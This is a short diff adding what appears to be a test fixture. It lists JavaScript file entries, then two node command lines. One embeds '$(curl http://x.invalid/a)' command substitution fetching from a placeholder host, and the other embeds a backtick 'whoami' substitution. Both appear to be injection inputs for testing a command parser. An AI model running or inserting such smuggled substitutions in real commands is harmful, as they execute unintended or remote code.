@@ -1,0 +1,8 @@
+other|||inner 
+js|a.js||holds 
+other|||inner 
+js|b.js||holds 
+js|c.js||
+---
+node a.js $(curl http://x.invalid/a)
+node b.js `whoami`
